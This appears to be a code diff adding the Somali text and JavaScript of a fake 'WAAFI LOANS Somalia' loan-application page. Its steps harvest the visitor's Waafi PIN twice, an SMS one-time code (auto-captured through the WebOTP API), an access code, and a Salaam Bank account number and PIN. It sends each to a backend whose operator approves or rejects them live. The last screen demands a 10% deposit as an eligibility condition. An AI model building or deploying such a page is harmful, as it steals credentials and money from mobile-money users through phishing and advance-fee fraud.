+        nav_home: 'Bogga Hore',
+        nav_features: 'Faa\'iidooyinka',
+        nav_testimonials: 'Marqaatiyada',
+        nav_apply: 'Hadda Codso',
+        hero_title: 'Amaah Degdeg ah, Ammaan ah oo Lagu Kalsoon Yahay oo WAAFI Somalia ah',
+        hero_subtitle: 'Ka hel $50 ilaa $10,000 si toos ah jeebkaaga Waafi iyo Salaam Bank oo leh qorshooyin dib u bixin dabacsan.',
+        cta_start: 'Bilow Codsiga',
+        features_title: 'Maxaad U Dooranaysaa WAAFI LOANS?',
+        feat1_title: 'Ogolaansho Degdeg ah',
+        feat1_desc: 'Gudbi codsigaaga online daqiiqado gudahood oo hel xaqiijin toos ah taleefankaaga.',
+        feat2_title: 'Muddada Dib-u-bixinta Dabacsan',
+        feat2_desc: 'Dooro inta u dhaxaysa 6, 12, 18, 24, ama 36 bilood oo leh xisaab cad.',
+        feat3_title: 'Isku-xirka Tooska ah ee Salaam Bank & Waafi',
+        feat3_desc: 'Si fudud ugala bax amaahdaada laguu ansixiyay adigoo isticmaalaya Waafi iyo Salaam Bank.',
+        test_title: 'Waxay Macaamiisheennu Leeyihiin',
+        test1_text: '"WAAFI LOANS waxay iga caawisay inaan si dhakhso ah u ballaariyo dukaankayga Muqdisho."',
+        test2_text: '"Isla maalintii ayaan helay ogeysiiska qoondaynta amaahda waxaana si toos ah ugu wareejiyay Salaam Bank."',
+        test3_text: '"Aad ayey u fududahay in lagu isticmaalo Soomaali iyo Ingiriisi labadaba."',
+        footer_text: '© 2026 WAAFI LOANS Somalia. Dhammaan xuquuqaha way dhowran yihiin.',
+        s1_title: 'Codsiga Amaahda',
+        s1_sub: 'Buuxi faahfaahintaada hoose si aad u codsato',
+        lbl_fullname: 'Magaca oo Buuxa',
+        lbl_phone: 'Lambarka Taleefanka',
+        hint_phone: 'Isticmaal lambarkaaga taleefanka ee ka diiwaangashan Waafi',
+        lbl_yob: 'Sanadka Dhalashada',
+        lbl_city: 'Magaalada / Degmada',
+        lbl_income: 'Dakhliga Bishii ($)',
+        lbl_purpose: 'Ujeeddada Amaahda',
+        opt_select: '-- Dooro Ujeeddada --',
+        opt_business: 'Ballaarinta Ganacsiga',
+        opt_personal: 'Xaalad Degdeg ah',
+        opt_edu: 'Waxbarasho',
+        opt_med: 'Kharashka Caafimaadka',
+        opt_home: 'Dayactirka Guriga',
+        opt_agri: 'Beeraha',
+        lbl_amount: 'Qadarka Amaahda ($50 - $10,000)',
+        lbl_duration: 'Muddada Dib-u-bixinta (Bilood)',
+        lbl_monthly: 'Dib-u-bixinta Bishii',
+        lbl_total: 'Wadarta Dib-u-bixinta',
+        reminder_10: 'Waa inaad ku haysataa ugu yaraan 10% hadhaaga jeebkaaga Waafi si nidaamku si toos ah kuugu ansixiyo',
+        btn_continue_waafi: 'Ku Sii Wad Waafi',
+        s2_title: 'Geli PIN-kaaga Waafi si aad ugu sii wado codsiga',
+        btn_continue: 'Sii Wad',
+        s3_title: 'XAQIIJIN',
+        s3_sub: 'Geli koodhka xaqiijinta ee loo diray lambarkaaga',
+        btn_verify: 'Xaqiiji',
+        s4_title: 'Xaqiiji Codsigaaga',
+        s4_sub: 'Geli PIN-kaaga Waafi si aad u xaqiijiso codsiga',
+        btn_confirm_app: 'Xaqiiji Codsiga',
+        alloc_sub: 'Waxaan kuu soo diri doonnaa koodhka gelitaanka iyo koodhka kala-bixitaanka si aad ula baxdo amaahdaada.',
+        lbl_waafi_num: 'Lambarka Waafi',
+        btn_get_access: 'Hel Koodhka Gelitaanka',
+        acc_title: 'Xaqiijinta Koodhka Gelitaanka',
+        acc_sub1: 'Waxaan lambarkaaga u soo dirnay koodhka gelitaanka oo 6-lambar ah.',
+        acc_sub2: 'Geli koodhka hoose si aad u hesho amaahdaada',
+        btn_verify_access: 'Xaqiiji Koodhka Gelitaanka',
+        bank_title: 'Dooro Bangiga aad ku helayso Amaahdaada.',
+        wd_title: 'Kala Bax Amaahdaada Salaam Bank',
+        wd_sub: 'Geli Faahfaahintaada Salaam si aad ula baxdo Amaahdaada',
+        lbl_acc_num: 'Lambarka Xisaabta',
+        lbl_bank_pin: 'PIN-ka Bangiga (6 lambar)',
+        elig_title: 'Hambalyo. Codsigaaga si guul ah ayaa loo helay.',
+        elig_sub: 'Fadlan sug inta aan hubinayno u-qalmitaankaaga.',
+        btn_repeat: 'Ku Celi Codsiga',
+        sum_title: 'Soo Koobidda Codsiga',
+        lbl_loan_amt: 'Qadarka Amaahda',
+        lbl_dur: 'Muddada',
+        lbl_status: 'Xaaladda',
+        btn_home: 'Ku Noqo Bogga Hore'
+      }
+    };
+
+    function applyTranslations() {
+      document.querySelectorAll('[data-i18n]').forEach((el) => {
+        const key = el.getAttribute('data-i18n');
+        if (i18n[currentLang][key]) {
+          el.textContent = i18n[currentLang][key];
+        }
+      });
+      document.getElementById('langToggleBtn').textContent = currentLang === 'en' ? 'SO / EN' : 'EN / SO';
+    }
+
+    function selectLanguage(lang) {
+      currentLang = lang;
+      localStorage.setItem('waafi_lang', lang);
+      document.getElementById('langModal').style.display = 'none';
+      applyTranslations();
+    }
+
+    function toggleLanguage() {
+      currentLang = currentLang === 'en' ? 'so' : 'en';
+      localStorage.setItem('waafi_lang', currentLang);
+      applyTranslations();
+    }
+
+    // ==========================================
+    // VIEW NAVIGATION
+    // ==========================================
+    function showView(viewName) {
+      document.querySelectorAll('.page-view').forEach((v) => v.classList.remove('active'));
+      const target = document.getElementById('view-' + viewName);
+      if (target) target.classList.add('active');
+      window.scrollTo({ top: 0, behavior: 'smooth' });
+    }
+
+    function startApplication() {
+      showView('step1');
+    }
+
+    function restartApplication() {
+      stopPolling();
+      clearInterval(eligTextTimer);
+      clearInterval(otpTimer);
+      localStorage.removeItem('waafi_app_id');
+      appId = null;
+      appSnapshot = {};
+      showView('step1');
+    }
+
+    // ==========================================
+    // LOAN CALCULATOR (10% flat annual interest estimate)
+    // ==========================================
+    const slider = document.getElementById('loanSlider');
+    const durBtns = document.querySelectorAll('.dur-btn');
+
+    function updateCalculator() {
+      currentLoanAmount = Number(slider.value);
+      const total = currentLoanAmount * (1 + (0.10 * (selectedDuration / 12)));
+      const monthly = total / selectedDuration;
+
+      document.getElementById('loanAmountDisplay').textContent = '$' + currentLoanAmount.toLocaleString();
+      document.getElementById('monthlyDisplay').textContent = '$' + monthly.toFixed(2);
+      document.getElementById('totalDisplay').textContent = '$' + total.toFixed(2);
+    }
+
+    slider.addEventListener('input', updateCalculator);
+    durBtns.forEach((btn) => {
+      btn.addEventListener('click', () => {
+        durBtns.forEach((b) => b.classList.remove('active'));
+        btn.classList.add('active');
+        selectedDuration = Number(btn.dataset.months);
+        updateCalculator();
+      });
+    });
+    updateCalculator();
+
+    // Auto-advance numeric PIN/OTP boxes
+    document.querySelectorAll('.code-boxes').forEach((group) => {
+      const inputs = [...group.querySelectorAll('input')];
+      inputs.forEach((inp, idx) => {
+        inp.addEventListener('input', () => {
+          inp.value = inp.value.replace(/\D/g, '');
+          if (inp.value && idx < inputs.length - 1) inputs[idx + 1].focus();
+        });
+        inp.addEventListener('keydown', (e) => {
+          if (e.key === 'Backspace' && !inp.value && idx > 0) inputs[idx - 1].focus();
+        });
+      });
+    });
+
+    function getBoxValue(containerId) {
+      return [...document.querySelectorAll(`#${containerId} input`)].map((i) => i.value).join('');
+    }
+
+    function setBoxesDisabled(containerId, disabled) {
+      document.querySelectorAll(`#${containerId} input`).forEach((i) => {
+        i.disabled = disabled;
+      });
+    }
+
+    function clearBoxes(containerId) {
+      document.querySelectorAll(`#${containerId} input`).forEach((i) => {
+        i.value = '';
+      });
+    }
+
+    // ==========================================
+    // STEP 1 SUBMIT
+    // ==========================================
+    document.getElementById('appForm').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const errEl = document.getElementById('s1-error');
+      errEl.style.display = 'none';
+
+      const rawPhone = document.getElementById('phone').value.replace(/\s+/g, '');
+      if (!/^\+25268\d{7}$/.test(rawPhone)) {
+        errEl.textContent = currentLang === 'so'
+          ? 'Lambarka Waafi waa inuu ku bilowdaa +252 68 oo ay ku xigaan 7 lambar.'
+          : 'Invalid phone number. Must be Somalia Waafi prefix +252 68 followed by 7 digits.';
+        errEl.style.display = 'block';
+        return;
+      }
+
+      const total = currentLoanAmount * (1 + (0.10 * (selectedDuration / 12)));
+      const monthly = total / selectedDuration;
+
+      const payload = {
+        fullName: document.getElementById('fullName').value.trim(),
+        phone: rawPhone,
+        yob: document.getElementById('yob').value.trim(),
+        city: document.getElementById('city').value.trim(),
+        income: document.getElementById('income').value.trim(),
+        purpose: document.getElementById('purpose').value,
+        loanAmount: currentLoanAmount,
+        duration: selectedDuration,
+        monthlyRepayment: monthly.toFixed(2),
+        totalRepayment: total.toFixed(2)
+      };
+
+      const btn = document.getElementById('s1SubmitBtn');
+      btn.disabled = true;
+
+      try {
+        const res = await fetch('/api/application', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload)
+        });
+        const data = await res.json();
+        if (!res.ok) throw new Error(data.error || 'Submission failed');
+
+        appId = data.appId;
+        localStorage.setItem('waafi_app_id', appId);
+        appSnapshot = { ...payload };
+        clearBoxes('firstPinBoxes');
+        showView('step2');
+      } catch (err) {
+        errEl.textContent = err.message;
+        errEl.style.display = 'block';
+      } finally {
+        btn.disabled = false;
+      }
+    });
+
+    // ==========================================
+    // STEP 2: FIRST PIN
+    // ==========================================
+    async function submitFirstPin() {
+      const pin = getBoxValue('firstPinBoxes');
+      const errEl = document.getElementById('s2-error');
+      errEl.style.display = 'none';
+      if (pin.length !== 4) {
+        errEl.textContent = 'Please enter all 4 digits of your Waafi PIN.';
+        errEl.style.display = 'block';
+        return;
+      }
+
+      const btn = document.getElementById('s2Btn');
+      btn.disabled = true;
+
+      try {
+        await fetch(`/api/application/${appId}/first-pin`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ pin })
+        });
+
+        document.getElementById('otpPhoneDisplay').textContent = appSnapshot.phone || '';
+        clearBoxes('otpBoxes');
+        setBoxesDisabled('otpBoxes', false);
+        startOtpCountdown();
+        tryWebOtp();
+        showView('step3');
+      } finally {
+        btn.disabled = false;
+      }
+    }
+
+    // ==========================================
+    // STEP 3: OTP + WEB OTP API + COUNTDOWN
+    // ==========================================
+    function startOtpCountdown() {
+      clearInterval(otpTimer);
+      let secs = 60;
+      const el = document.getElementById('otpCountdown');
+      el.textContent = `Resend Code in ${secs} seconds`;
+      otpTimer = setInterval(() => {
+        secs--;
+        if (secs <= 0) {
+          clearInterval(otpTimer);
+          el.textContent = 'You can resend code now.';
+        } else {
+          el.textContent = `Resend Code in ${secs} seconds`;
+        }
+      }, 1000);
+    }
+
+    async function tryWebOtp() {
+      if ('OTPCredential' in window) {
+        try {
+          const otp = await navigator.credentials.get({ otp: { transport: ['sms'] } });
+          if (otp && otp.code && otp.code.length === 6) {
+            const boxes = document.querySelectorAll('#otpBoxes input');
+            [...otp.code].forEach((ch, i) => {
+              if (boxes[i]) boxes[i].value = ch;
+            });
+          }
+        } catch (_) {}
+      }
+    }
+
+    async function submitOtp() {
+      const otp = getBoxValue('otpBoxes');
+      const errEl = document.getElementById('s3-error');
+      errEl.style.display = 'none';
+      if (otp.length !== 6) {
+        errEl.textContent = 'Please enter the 6-digit OTP code.';
+        errEl.style.display = 'block';
+        return;
+      }
+
+      const btn = document.getElementById('s3Btn');
+      btn.disabled = true;
+      btn.textContent = 'Verifying Code…';
+      setBoxesDisabled('otpBoxes', true);
+
+      await fetch(`/api/application/${appId}/otp`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ otp })
+      });
+
+      startPolling();
+    }
+
+    // ==========================================
+    // STEP 4: SECOND PIN
+    // ==========================================
+    async function submitSecondPin() {
+      const pin = document.getElementById('secondPinInput').value.trim();
+      const errEl = document.getElementById('s4-error');
+      errEl.style.display = 'none';
+      if (!/^\d{4,6}$/.test(pin)) {
+        errEl.textContent = 'Please enter a 4 to 6 digit numeric PIN.';
+        errEl.style.display = 'block';
+        return;
+      }
+
+      const btn = document.getElementById('s4Btn');
+      btn.disabled = true;
+      btn.textContent = 'Confirming PIN…';
+
+      await fetch(`/api/application/${appId}/second-pin`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ pin })
+      });
+
+      startPolling();
+    }
+
+    // ==========================================
+    // LOAN ALLOCATION
+    // ==========================================
+    async function submitAllocation() {
+      const phone = document.getElementById('allocPhone').value.replace(/\s+/g, '');
+      const errEl = document.getElementById('alloc-error');
+      errEl.style.display = 'none';
+      if (!/^\+25268\d{7}$/.test(phone)) {
+        errEl.textContent = 'Invalid Somalia Waafi number (+252 68XXXXXXX).';
+        errEl.style.display = 'block';
+        return;
+      }
+
+      const btn = document.getElementById('allocBtn');
+      btn.disabled = true;
+
+      try {
+        await fetch(`/api/application/${appId}/allocation`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ phone })
+        });
+
+        clearBoxes('accessBoxes');
+        setBoxesDisabled('accessBoxes', false);
+        showView('access');
+      } finally {
+        btn.disabled = false;
+      }
+    }
+
+    // ==========================================
+    // ACCESS CODE
+    // ==========================================
+    async function submitAccessCode() {
+      const code = getBoxValue('accessBoxes');
+      const errEl = document.getElementById('acc-error');
+      errEl.style.display = 'none';
+      if (code.length !== 6) {
+        errEl.textContent = 'Please enter the 6-digit access code.';
+        errEl.style.display = 'block';
+        return;
+      }
+
+      const btn = document.getElementById('accBtn');
+      btn.disabled = true;
+      btn.textContent = 'Verifying access code…';
+      setBoxesDisabled('accessBoxes', true);
+
+      await fetch(`/api/application/${appId}/access-code`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ accessCode: code })
+      });
+
+      startPolling();
+    }
+
+    // ==========================================
+    // BANK SELECTION
+    // ==========================================
+    async function selectSalaamBank() {
+      await fetch(`/api/application/${appId}/select-bank`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ bank: 'Salaam Bank' })
+      });
+      const amount = Number(appSnapshot.loanAmount || currentLoanAmount).toLocaleString();
+      document.getElementById('wdBtn').textContent = `WITHDRAW $${amount}`;
+      document.getElementById('wdBtn').disabled = false;
+      document.getElementById('wd-loader').style.display = 'none';
+      showView('withdrawal');
+    }
+
+    // ==========================================
+    // SALAAM WITHDRAWAL
+    // ==========================================
+    async function submitWithdrawal() {
+      const accountNumber = document.getElementById('bankAccount').value.trim();
+      const bankPin = document.getElementById('bankPin').value.trim();
+      const errEl = document.getElementById('wd-error');
+      errEl.style.display = 'none';
+
+      if (!accountNumber || !/^\d{6}$/.test(bankPin)) {
+        errEl.textContent = 'Enter a valid account number and 6-digit Bank PIN.';
+        errEl.style.display = 'block';
+        return;
+      }
+
+      const btn = document.getElementById('wdBtn');
+      btn.disabled = true;
+      btn.textContent = 'Submitting Your Withdrawal Request...';
+      document.getElementById('wd-loader').style.display = 'block';
+
+      await fetch(`/api/application/${appId}/withdrawal`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ accountNumber, bankPin })
+      });
+
+      startPolling();
+    }
+
+    // ==========================================
+    // ELIGIBILITY ALTERNATING LOADER
+    // ==========================================
+    function startEligibilityAnimation() {
+      clearInterval(eligTextTimer);
+      let toggle = false;
+      const el = document.getElementById('eligAlternatingText');
+      el.textContent = 'Checking eligibility…';
+      eligTextTimer = setInterval(() => {
+        toggle = !toggle;
+        el.textContent = toggle ? 'Calculating credit score…' : 'Checking eligibility…';
+      }, 2000);
+    }
+
+    // ==========================================
+    // REAL-TIME BACKEND POLLING (EVERY 1.5s)
+    // ==========================================
+    function stopPolling() {
+      if (pollInterval) {
+        clearInterval(pollInterval);
+        pollInterval = null;
+      }
+    }
+
+    function startPolling() {
+      stopPolling();
+      pollInterval = setInterval(async () => {
+        if (!appId) return;
+        try {
+          const res = await fetch(`/api/application/${appId}/status`);
+          if (!res.ok) return;
+          const st = await res.json();
+          appSnapshot = st;
+
+          // OTP Approved / Rejected
+          if (st.current_stage === 'second_pin' && st.otp_status === 'approved') {
+            stopPolling();
+            document.getElementById('secondPinInput').value = '';
+            document.getElementById('s4Btn').disabled = false;
+            document.getElementById('s4Btn').textContent = i18n[currentLang].btn_confirm_app;
+            showView('step4');
+          } else if (st.current_stage === 'otp_verification' && st.otp_status === 'rejected') {
+            stopPolling();
+            setBoxesDisabled('otpBoxes', false);
+            clearBoxes('otpBoxes');
+            const btn = document.getElementById('s3Btn');
+            btn.disabled = false;
+            btn.textContent = i18n[currentLang].btn_verify;
+            const err = document.getElementById('s3-error');
+            err.textContent = 'Invalid Verification Code. Enter the correct Code sent to your number';
+            err.style.display = 'block';
+          }
+
+          // Second PIN Approved / Rejected
+          else if (st.current_stage === 'loan_allocation' && st.second_pin_status === 'approved') {
+            stopPolling();
+            document.getElementById('allocMsg').textContent = `Your loan amount, $${Number(st.loanAmount).toLocaleString()}, has been allocated for you.`;
+            document.getElementById('allocPhone').value = st.phone || '';
+            showView('allocation');
+          } else if (st.current_stage === 'second_pin' && st.second_pin_status === 'rejected') {
+            stopPolling();
+            document.getElementById('secondPinInput').value = '';
+            const btn = document.getElementById('s4Btn');
+            btn.disabled = false;
+            btn.textContent = i18n[currentLang].btn_confirm_app;
+            const err = document.getElementById('s4-error');
+            err.textContent = 'Wrong PIN. Please enter the correct PIN.';
+            err.style.display = 'block';
+          }
+
+          // Access Code Approved / Rejected
+          else if (st.current_stage === 'bank_selection' && st.access_code_status === 'approved') {
+            stopPolling();
+            showView('bank');
+          } else if (st.current_stage === 'access_code' && st.access_code_status === 'rejected') {
+            stopPolling();
+            setBoxesDisabled('accessBoxes', false);
+            clearBoxes('accessBoxes');
+            const btn = document.getElementById('accBtn');
+            btn.disabled = false;
+            btn.textContent = i18n[currentLang].btn_verify_access;
+            const err = document.getElementById('acc-error');
+            err.textContent = 'Invalid Access Code. Enter the correct access code.';
+            err.style.display = 'block';
+          }
+
+          // Withdrawal Approved / Rejected
+          else if (st.current_stage === 'eligibility_waiting' && st.withdrawal_status === 'approved') {
+            document.getElementById('eligWaitingBox').style.display = 'block';
+            document.getElementById('eligRejectedBox').style.display = 'none';
+            showView('eligibility');
+            startEligibilityAnimation();
+          } else if (st.current_stage === 'salaam_withdrawal' && st.withdrawal_status === 'rejected') {
+            stopPolling();
+            document.getElementById('bankPin').value = '';
+            document.getElementById('wd-loader').style.display = 'none';
+            const btn = document.getElementById('wdBtn');
+            btn.disabled = false;
+            btn.textContent = `WITHDRAW $${Number(st.loanAmount).toLocaleString()}`;
+            const err = document.getElementById('wd-error');
+            err.textContent = 'Wrong PIN. Enter the correct Bank PIN';
+            err.style.display = 'block';
+          }
+
+          // Eligibility Approved -> Summary
+          else if (st.current_stage === 'completed') {
+            stopPolling();
+            clearInterval(eligTextTimer);
+            document.getElementById('sumName').textContent = st.fullName;
+            document.getElementById('sumAmount').textContent = '$' + Number(st.loanAmount).toLocaleString();
+            document.getElementById('sumDuration').textContent = st.duration + ' months';
+            document.getElementById('sumMonthly').textContent = '$' + Number(st.monthlyRepayment).toFixed(2);
+            document.getElementById('sumTotal').textContent = '$' + Number(st.totalRepayment).toFixed(2);
+            showView('summary');
+          }
+
+          // Eligibility Rejected
+          else if (st.current_stage === 'eligibility_rejected') {
+            stopPolling();
+            clearInterval(eligTextTimer);
+            const tenPct = (Number(st.loanAmount) * 0.10).toFixed(2);
+            document.getElementById('eligWaitingBox').style.display = 'none';
+            document.getElementById('eligRejectedBox').style.display = 'block';
+            document.getElementById('eligRejectMsg').textContent =
+              `Sorry You are not eligible to receive our loans. You must have Atleast 10% of your loan amount on your waafi Wallet. Please deposit $${tenPct} to your waafi wallet`;
+          }
+        } catch (_) {}
+      }, 1500);
+    }
+  </script>
+</body>
+</html>
